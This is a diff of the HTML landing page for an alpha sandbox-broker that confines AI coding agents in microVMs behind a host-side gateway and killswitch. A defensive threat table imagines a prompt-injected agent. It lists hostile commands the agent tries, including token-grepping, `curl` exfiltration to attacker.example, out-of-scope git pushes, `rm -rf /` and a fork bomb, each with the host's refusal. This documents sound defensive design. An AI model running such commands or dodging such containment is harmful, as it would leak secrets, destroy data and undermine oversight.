+              <button type="button" data-k="model" aria-pressed="false">Claude Code</button>
+              <button type="button" data-k="mcp" aria-pressed="false">MCP tool</button>
             </div>
-<pre>b -X POST http://broker/v1/sandboxes -d '{
-  "profile": "deps-npm",
-  "grants": ["git.fetch", "git.push", "github.pr"]
-}'
-<span class="o">{"name": "sw-mybot-1", "status": "running", …}</span></pre>
-          </li>
-          <li>
-            <div>
-              <h3>Clone and install</h3>
-              <p>Git reaches the private repository through the gateway, which fetches with a read-only token for <code>acme/web</code>. <code>npm ci</code> goes through the proxy.</p>
-              <span class="where cap">3 · capabilities</span> <span class="where egress">2 · network</span>
-            </div>
-<pre>b -X POST http://broker/v1/sandboxes/sw-mybot-1/commands \
-  -d '{"command": "git", "args": ["clone", "cap::github/acme/web"]}'
+            <span class="t" id="lz-ask-cmd">git push origin HEAD:bot/fix-123</span>
+            <span class="sees" id="lz-ask-sees" aria-live="polite">sees: the push goes through</span>
+            <span class="proof" id="lz-ask-proof">Checked against real GitHub.</span>
+          </div></div>
 
-b -X POST http://broker/v1/sandboxes/sw-mybot-1/commands \
-  -d '{"command": "npm", "args": ["ci"], "cwd": "/work/sandbox/web"}'</pre>
-          </li>
-          <li>
-            <div>
-              <h3>Cut the network, then let the agent loose</h3>
-              <p>From here the code can edit, build and test, and has nowhere to send what it reads.</p>
-              <span class="where control">1 · control</span>
-            </div>
-<pre>b -X PUT http://broker/v1/sandboxes/sw-mybot-1/profile \
-  -d '{"profile": "deny-all"}'
-
-b -X POST http://broker/v1/sandboxes/sw-mybot-1/commands \
-  -d '{"command": "npm", "args": ["test"], "cwd": "/work/sandbox/web"}'</pre>
-          </li>
-          <li>
-            <div>
-              <h3>Push the branch, open the pull request</h3>
-              <p>Both run inside the guest, by the agent's own code.</p>
-              <span class="where cap">3 · capabilities</span>
-            </div>
-<pre><span class="c"># in the guest</span>
-git push origin HEAD:bot/fix-123
-
-curl --unix-socket "$SB_CAP_SOCK" \
-  http://cap/call/github.pr/repos/acme/web/pulls \
-  -H 'content-type: application/json' \
-  -d '{"title": "Fix 123", "head": "bot/fix-123", "base": "main"}'</pre>
-          </li>
-          <li>
-            <div>
-              <h3>Keep it or throw it away</h3>
-              <p>Delete it and its disk goes too. Or make it persistent, stop it, and resume it tomorrow.</p>
-              <span class="where control">1 · control</span>
-            </div>
-<pre>b -X DELETE http://broker/v1/sandboxes/sw-mybot-1</pre>
-          </li>
-        </ol>
+        <div class="c h r5"><div class="card">
+          <h3>Killswitch</h3>
+          <button type="button" id="lz-revoke" aria-pressed="false"><span class="mono">sandbox-broker control revoke sw-dev-1</span></button>
+          <button type="button" class="reset" id="lz-reset" hidden>Reset the diagram</button>
+          <p>Network to deny-all, grants to none, live streams cut. The mark is sticky. <span class="mono">control stop</span> is the emergency stop: it halts the VM.</p>
+          <p class="planned"><b>Planned, not shipped:</b> a decoy credential seen in the VM's output or in a gateway call pulls this switch by itself (honeytokens, proposal 0007).</p>
+        </div></div>
+        <div class="w r5"></div>
+        <div class="c v r5"><div class="node"><span class="t">GET /_grants</span><span id="lz-grants" aria-live="polite">holds: git.push, github.pr, model.messages, tools.mcp</span></div></div>
       </div>
-    </details>
+      </div>
+</section>
+
+<section class="sec" id="why" aria-labelledby="h-why">
+  <h2 id="h-why">Hiding the key is half of it</h2>
+  <p>A proxy that swaps a placeholder for the real token keeps the key safe. The code still has the token's full reach while it runs. hostside moves the decision as well as the key: the sandbox asks for one operation, and the host checks which one.</p>
+  <div class="tbl" tabindex="0" role="region" aria-label="Comparison of three designs"><table class="matrix">
+    <thead><tr><th></th><th class="lite">Token in the sandbox</th><th class="lite">Token swapped in by a proxy</th><th class="us">hostside</th></tr></thead>
+    <tbody>
+      <tr><th scope="row">Where the key is</th><td>In the sandbox</td><td>On the host, in the proxy</td><td class="us">On the host, in the gateway</td></tr>
+      <tr><th scope="row">What hostile code can take</th><td>The key</td><td>Nothing</td><td class="us">Nothing</td></tr>
+      <tr><th scope="row">What it can do while it runs</th><td>Anything the key can</td><td>Anything the key can</td><td class="us">What you named: this repository, this branch prefix, this route, this many calls</td></tr>
+      <tr><th scope="row">What the sandbox must trust</th><td>Nothing extra</td><td>The proxy's root CA</td><td class="us">Nothing extra. TLS stays end to end</td></tr>
+      <tr><th scope="row">Unmodified <code>gh</code> and SDKs</th><td>Work</td><td>Work</td><td class="us lost">Don't. Git goes through a <code>cap::</code> remote. Other clients need a base URL you can point at the gateway</td></tr>
+      <tr><th scope="row">Data leaving by an allowed host or a free-text field</th><td>Possible</td><td>Possible</td><td class="us lost">Possible</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section class="sec" id="meets" aria-labelledby="h-meets">
+  <h2 id="h-meets">What hostile code meets</h2>
+  <p>Say an issue comment talks the model into trying something else. Each attempt is made in the sandbox. Each answer comes from the host.</p>
+  <div class="tbl" tabindex="0" role="region" aria-label="What hostile code meets"><table class="meets">
+    <thead><tr><th class="lite">In the sandbox, the code tries</th><th>On the host</th></tr></thead>
+    <tbody>
+      <tr><td><code>env | grep -i token</code></td><td><b>Nothing to find.</b> No key is in the VM unless you put one there.</td></tr>
+      <tr><td><code>curl https://attacker.example -d @src.tar</code></td><td><b>No route.</b> No NIC. The proxy answers only for names on the list, on port 443.</td></tr>
+      <tr><td><code>git push origin HEAD:main</code></td><td><b class="bad">403 scope.</b> Checked ref by ref, before any token exists.</td></tr>
+      <tr><td><code>git clone cap::github/acme/payroll</code></td><td><b class="bad">403 scope.</b> A token is minted for one repository, and only one the grant reaches.</td></tr>
+      <tr><td>A comment on someone else's pull request</td><td><b class="bad">403 scope</b> or <b class="bad">422 content</b>, where the capability sets those rules.</td></tr>
+      <tr><td>Pull requests or model calls in a loop</td><td><b class="bad">429.</b> Concurrent, per-minute and per-day ceilings.</td></tr>
+      <tr><td><code>sudo rm -rf /</code>, a fork bomb, a full disk</td><td><b>It breaks its own VM.</b> CPU, memory, disk and lifetime are bounded from outside.</td></tr>
+    </tbody>
+  </table></div>
+  <p><b>What this doesn't close.</b> Command output still reaches your tooling and your model. Any allowed hostname or free-text field can carry data out. A pushed branch runs whatever CI you attach to it. The full list is under <a href="./security.html#gaps">known gaps</a>.</p>
+</section>
+
+<section class="sec" id="run" aria-labelledby="h-run">
+  <h2 id="h-run">Run the proof</h2>
+  <p>Real Firecracker, the jailer, the proxy and the gateway in one container, with a stand-in code host in GitHub's place. It runs the smoke test across its phases.</p>
+  <dl class="facts">
+    <div><dt>Host</dt><dd>Linux on x86-64 with <code>/dev/kvm</code>, <code>/dev/vhost-vsock</code> and cgroups v2.</dd></div>
+    <div><dt>To build</dt><dd>Docker, and stable Rust with the <code>x86_64-unknown-linux-musl</code> target.</dd></div>
+    <div><dt>It downloads</dt><dd>Firecracker v1.18.0 and its CI kernel 6.18.62, each checked against a pinned sum.</dd></div>
+  </dl>
+  <div class="cols">
+    <div>
+      <h3>Build it and prove it</h3>
+<pre tabindex="0">image/fetch-kernel.sh   <i># kernel, Firecracker</i>
+image/build.sh          <i># the guest image</i>
+cargo build --release --locked
+scripts/kvm_proof.sh</pre>
+      <p>A pass prints <code>Summary: N/N checks passed</code>, about a minute once everything is built. No credential outlives the run.</p>
+    </div>
+    <div>
+      <h3>Keep the stack up</h3>
+<pre tabindex="0">SB_HOLD=1 SB_HOLD_DIR=/path/to/a/directory/of/yours \
+  scripts/kvm_proof.sh</pre>
+      <p>The same stack, with one client, <code>dev</code>, on <code>$SB_HOLD_DIR/dev/api.sock</code>. Your uid is its caller.</p>
+    </div>
+    <div>
+      <h3>Then drive one, from another shell</h3>
+<pre tabindex="0">SB_HOLD_DIR=/path/to/a/directory/of/yours
+c() { curl -s --unix-socket "$SB_HOLD_DIR/dev/api.sock" "$@"; echo; }
+c -X POST http://broker/v1/sandboxes \
+  -d '{"task":"smoke","persistent":true}'
+c -X POST http://broker/v1/sandboxes/sw-dev-1/commands \
+  -d '{"command":"echo","args":["hi"]}'
+c -X POST http://broker/v1/sandboxes/sw-dev-1/stop</pre>
+      <p>The README has the full flow and a config for the broker alone.</p>
+    </div>
   </div>
 </section>
 
-<section>
-  <div class="wrap">
-    <h2>Read on</h2>
-    <div class="next">
-      <a href="./channels.html"><strong>The three ways out</strong><span>The control API, network profiles and capabilities, each in more detail.</span></a>
-      <a href="./capabilities.html"><strong>Capabilities</strong><span>Writing a menu, granting it, and adding a tool of your own.</span></a>
-      <a href="./security.html"><strong>Security</strong><span>Who is trusted with what, what was tested, and the known gaps.</span></a>
+<section class="sec" id="fit" aria-labelledby="h-fit">
+  <h2 id="h-fit">When it fits, and when it doesn't</h2>
+  <div class="cols fit">
+    <div class="yes">
+      <h3>Built for</h3>
+      <ul>
+        <li><b>One Linux host with KVM.</b> One Unix socket per client. Identity is the caller's uid, so the control plane has no API keys to leak.</li>
+        <li><b>Your own bot, harness or CLI agent.</b> HTTP and JSON over a socket, commands that outlive their caller, and a list of live grants a model can read.</li>
+        <li><b>Narrow operations you can audit.</b> Explicit calls to the gateway, in exchange for checks on repository, branch, route, body and quota.</li>
+        <li><b>Separate sandboxes for separate trust.</b> Keep an untrusted repository away from push rights by giving it its own sandbox.</li>
+      </ul>
+    </div>
+    <div class="not">
+      <h3>Not built for</h3>
+      <ul>
+        <li><b>Unmodified CLIs over HTTPS.</b> If <code>gh</code> or an arbitrary SDK must work untouched, an intercepting proxy fits better.</li>
+        <li><b>macOS laptops, Kubernetes fleets, hosted multi-tenant services.</b> It assumes one Linux host, and one of its processes runs as root there.</li>
+        <li><b>Turnkey agent hosting.</b> You get a machine and a wall. Prompts, orchestration and approvals stay in your tooling.</li>
+        <li><b>Tool calls that must start in under 100 ms.</b> A microVM cold-boots in about 1.8 s. There are no memory snapshots.</li>
+      </ul>
     </div>
   </div>
+</section>
+
+<section class="sec" id="proven" aria-labelledby="h-proven">
+  <h2 id="h-proven">What's proven, what isn't</h2>
+  <p>Alpha. Self-hosted, Linux only. Read the <a href="./security.html#gaps">known gaps</a> before you rely on it.</p>
+  <ul class="ledger">
+    <li class="full"><b>git fetch and push through the gateway</b><span>52 of 52 checks against real GitHub, on a scratch repository.</span></li>
+    <li class="half"><b>Pull requests, model calls, MCP tools</b><span>Against stand-ins only.</span></li>
+    <li class="half"><b>Claude Code in a VM with no network</b><span>One turn and one MCP tool call, by hand, against stand-ins.</span></li>
+    <li class="none"><b>Honeytokens</b><span>Planned: a decoy credential that trips the killswitch by itself. Not in the tree.</span></li>
+    <li class="none"><b>Outside security review</b><span>None yet. Not audited.</span></li>
+  </ul>
+  <p class="key">Filled: checked against the real thing. Half: against a stand-in. Hollow: not yet.</p>
 </section>
 
 </main>
-
-<footer>
-  <div class="wrap">
-    The specifications live with the code:
-    <a href="https://github.com/storkme/sandbox-broker/blob/main/SPEC.md">SPEC.md</a> (the API),
-    <a href="https://github.com/storkme/sandbox-broker/blob/main/docs/cap.md">docs/cap.md</a> (capabilities),
-    <a href="https://github.com/storkme/sandbox-broker/blob/main/docs/engine.md">docs/engine.md</a> (the guest) and
-    <a href="https://github.com/storkme/sandbox-broker/blob/main/docs/runner.md">docs/runner.md</a> (the runner and the proxy).
-  </div>
+<footer class="foot">
+  <span class="wm"><b>host</b><i>side</i></span>
+  <a href="./channels.html">Ways out</a><a href="./capabilities.html">Capabilities</a><a href="./security.html">Security</a><span>Apache-2.0 or MIT</span>
 </footer>
+</div>
 
+<script>
+(function () {
+  var $ = function (s, r) { return (r || document).querySelector(s); };
+  var $$ = function (s, r) { return [].slice.call((r || document).querySelectorAll(s)); };
+  var calm = matchMedia('(prefers-reduced-motion: reduce)').matches;
+  function press(group, btn) { $$('button', group).forEach(function (b) { b.setAttribute('aria-pressed', b === btn ? 'true' : 'false'); }); }
+  document.documentElement.classList.add('js');
+
+  // the background figure: #bg=bands|rules|grid|bricks|contours|shards|none picks one to compare
+  function fromHash() {
+    var root = document.documentElement, b = (location.hash.match(/bg=(\w+)/) || [])[1];
+    if (b) root.dataset.bg = b;
+    if (/wall=ink/.test(location.hash)) root.dataset.wall = 'ink'; else delete root.dataset.wall;
+  }
+  fromHash(); addEventListener('hashchange', fromHash);
+  (function () {
+    // contour lines around the top-left corner, like a hill seen on a map
+    var d = '';
+    for (var r = 110; r < 1900; r += 86) {
+      for (var k = 0; k <= 96; k++) {
+        var a = (-12 + k * 1.2) * Math.PI / 180;
+        var q = r * (1 + 0.075 * Math.sin(3 * a + r * 0.004) + 0.04 * Math.sin(6.3 * a - r * 0.011));
+        d += (k ? 'L' : 'M') + (q * Math.cos(a) - 70).toFixed(1) + ' ' + (q * Math.sin(a) - 90).toFixed(1);
+      }
+    }
+    $('.b-contours').innerHTML = '<path d="' + d + '"/>';
+  })();
+
+  // the two lists: one row per tick with an S-curve, the right list half a tick behind;
+  // a word that has scrolled out of sight comes back as a different one, at random
+  var running = true;
+  function ticker(ul, period, move, offset) {
+    var pool = $$('li', ul).map(function (li) { return li.innerHTML; });
+    ul.innerHTML = '';
+    for (var i = 0; i < 6; i++) { var li = document.createElement('li'); li.innerHTML = pool[i % pool.length]; ul.appendChild(li); }
+    function step() {
+      ul.style.transition = 'transform ' + move + 'ms cubic-bezier(.65, 0, .35, 1)';
+      ul.style.transform = 'translateY(calc(var(--row) * -1))';
+      var out = ul.firstElementChild;
+      out.style.transition = 'opacity ' + Math.round(move * 0.75) + 'ms ease-in';
+      out.style.opacity = 0;
+      setTimeout(function () {
+        var first = ul.firstElementChild, shown = [].map.call(ul.children, function (x) { return x.innerHTML; });
+        var rest = pool.filter(function (w) { return shown.indexOf(w) < 0; });
+        if (rest.length) first.innerHTML = rest[Math.floor(Math.random() * rest.length)];
+        ul.appendChild(first);
+        first.style.transition = 'none';
+        first.style.opacity = '';
+        ul.style.transition = 'none';
+        ul.style.transform = 'none';
+      }, move + 40);
+    }
+    setTimeout(function () { if (running) step(); setInterval(function () { if (running) step(); }, period); }, offset);
+  }
+  if ('IntersectionObserver' in window) new IntersectionObserver(function (es) { running = es[es.length - 1].isIntersecting; }).observe($('.open'));
+  if (!calm) { var uls = $$('.window ul'); ticker(uls[0], 1800, 700, 900); ticker(uls[1], 1800, 700, 1800); }
+
+  // example cards: each flips through its examples, the three out of step with one another;
+  // it holds while pointed at or focused, and for good once a dot is chosen
+  $$('.flip').forEach(function (box, n) {
+    var exs = $$('.ex', box), i = 0, hold = false, vis = !('IntersectionObserver' in window);
+    var label = $('.lane em.a', box.closest('.beat')), dots = document.createElement('div');
+    dots.className = 'dots'; dots.setAttribute('role', 'group'); dots.setAttribute('aria-label', 'Examples: ' + ($('b', box) || box).textContent.trim().slice(0, 40));
+    exs.forEach(function (e, k) {
+      var b = document.createElement('button');
+      b.type = 'button'; b.setAttribute('aria-label', 'Example ' + (k + 1) + ' of ' + exs.length);
+      b.addEventListener('click', function () { hold = true; show(k); });
+      dots.appendChild(b);
+    });
+    box.appendChild(dots);
+    function show(k) {
+      exs.forEach(function (e, j) { e.classList.toggle('was', j === i && j !== k); e.classList.toggle('on', j === k); });
+      i = k;
+      $$('button', dots).forEach(function (b, j) { b.setAttribute('aria-pressed', j === k ? 'true' : 'false'); });
+      if (label && exs[k].dataset.a != null) label.textContent = exs[k].dataset.a;
+    }
+    show(0);
+    if (calm) return;
+    if (!vis) new IntersectionObserver(function (es) { vis = es[es.length - 1].isIntersecting; }).observe(box);
+    setTimeout(function () { setInterval(function () { if (vis && !hold && !box.matches(':hover, :focus-within')) show((i + 1) % exs.length); }, 3800); }, n * 1250);
+  });
+
+  // key words first: a beat's key words are solid from the start; the rest fills in when it is reached
+  var beats = $$('.beat');
+  if ('IntersectionObserver' in window && !calm) {
+    var io = new IntersectionObserver(function (es) { es.forEach(function (e) {
+      // a beat taller than the screen can never be 45% in view: it counts as reached at 10%
+      if (e.isIntersecting && (e.intersectionRatio >= 0.45 || e.boundingClientRect.height > innerHeight)) { e.target.classList.add('seen'); io.unobserve(e.target); }
+    }); }, { threshold: [0.1, 0.45] });
+    beats.forEach(function (b) { io.observe(b); });
+  } else beats.forEach(function (b) { b.classList.add('seen'); });
+
+  // three lanes
+  (function () {
+    var lz = $('#lz'), want = 'registry.npmjs.org', left = 900, key = 'push';
+    var lists = { 'deny-all': [], 'deps-npm': ['registry.npmjs.org'], 'github': ['github.com'], 'deps-rust': ['index.crates.io', 'static.crates.io'] };
+    var checks = ['who', 'grant', 'scope', 'rate', 'body', 'quota'];
+    var asks = {
+      push: { cmd: 'git push origin HEAD:bot/fix-123', out: 'GitHub', leaves: "The host's own call, with a token it mints: one repo, an hour at most.", sees: 'the push goes through', proof: 'Checked against real GitHub.' },
+      main: { cmd: 'git push origin HEAD:main', out: 'GitHub', fail: 'scope', proof: 'Checked against real GitHub.' },
+      pr: { cmd: 'curl --unix-socket "$SB_CAP_SOCK" \\\n  http://cap/call/github.pr/repos/o/r/pulls', out: 'GitHub', leaves: "The host's own call. The PR's head must be a bot/ branch. No merge.", sees: 'the new PR', proof: 'Checked against a stand-in so far.' },
+      model: { cmd: 'ANTHROPIC_BASE_URL=http://127.0.0.1:8787/call/model.messages \\\n  claude', out: 'Model API', leaves: 'The host attaches its key and calls the provider. The VM holds a dummy.', sees: "the model's answer, streamed", proof: 'Claude Code ran a turn this way, against a stand-in.' },
+      mcp: { cmd: '"url": "http://127.0.0.1:18787/call/tools.mcp/mcp"', out: 'Your MCP server', leaves: "The host's own call to the server you configured.", sees: 'the tool result', proof: 'Checked against a stand-in so far.' }
+    };
+    function list() { return $('input[name=lz-list]:checked', lz).value; }
+    function clock() { var t = Math.floor(left / 60) + ':' + ('0' + left % 60).slice(-2); $$('.clk', lz).forEach(function (c) { c.textContent = t; }); }
+    function fetchState() {
+      var ok = lists[list()].indexOf(want) >= 0;
+      lz.classList.toggle('fetch-no', !ok);
+      $('#lz-fetch-v').innerHTML = ok ? want + ' is on this list. Tunnel opened, TLS unread.' : '<span class="bad">refused</span> ' + want + ' is not on this list.';
+      var s = $('#lz-fetch-sees'); s.textContent = ok ? 'sees: packages install' : 'sees: 403 Forbidden'; s.classList.toggle('refused', !ok);
+    }
+    function askState() {
+      var a = asks[key], fail = lz.classList.contains('revoked') ? 'grant' : a.fail, at = checks.indexOf(fail);
+      lz.classList.toggle('ask-no', !!fail);
+      $('#lz-chk').innerHTML = checks.map(function (c, i) { return at < 0 || i < at ? '<span>' + c + ' ✓</span>' : i === at ? '<span class="bad">' + c + ' ✕</span>' : '<span class="skip">' + c + '</span>'; }).join('');
+      $('#lz-ask-cmd').textContent = a.cmd; $('#lz-ask-cmd').style.whiteSpace = 'pre-wrap';
+      $('#lz-ask-out').textContent = a.out;
+      $('#lz-ask-leaves').textContent = fail ? 'Nothing leaves. No token is minted.' : a.leaves;
+      var s = $('#lz-ask-sees'); s.textContent = 'sees: ' + (fail ? 'HTTP 403 ' + (fail === 'grant' ? 'not_granted' : fail) : a.sees); s.classList.toggle('refused', !!fail);
+      $('#lz-ask-proof').textContent = a.proof;
+    }
+    $$('input[name=lz-list]', lz).forEach(function (r) { r.addEventListener('change', function () { if (list() === 'deny-all') left = 900; fetchState(); clock(); }); });
+    $$('#lz-pick button').forEach(function (b) { b.addEventListener('click', function () { key = b.dataset.k; press($('#lz-pick'), b); askState(); }); });
+    // a revoke is one-way, as the real one is; the reset is the diagram's, not the product's
+    var before = null;
+    function revoked(on) {
+      lz.classList.toggle('revoked', on);
+      $('#lz-revoke').setAttribute('aria-pressed', on); $('#lz-revoke').disabled = on; $('#lz-reset').hidden = !on;
+      $$('input[name=lz-list]', lz).forEach(function (r) { r.disabled = on; });
+      if (on) { before = $('input[name=lz-list]:checked', lz); $('#lz-l0').checked = true; left = 900; }
+      else if (before) before.checked = true;
+      $('#lz-grants').textContent = on ? 'holds: nothing' : 'holds: git.push, github.pr, model.messages, tools.mcp';
+      fetchState(); askState(); clock();
+    }
+    $('#lz-revoke').addEventListener('click', function () { revoked(true); $('#lz-reset').focus(); });
+    $('#lz-reset').addEventListener('click', function () { revoked(false); $('#lz-revoke').focus(); });
+    fetchState(); askState(); clock();
+    // the open list's clock runs in real time; switching between open lists does not reset it
+    setInterval(function () { if (list() === 'deny-all') return; if (--left <= 0) { $('#lz-l0').checked = true; left = 900; fetchState(); } clock(); }, 1000);
+  })();
+})();
+</script>
 </body>
 </html>
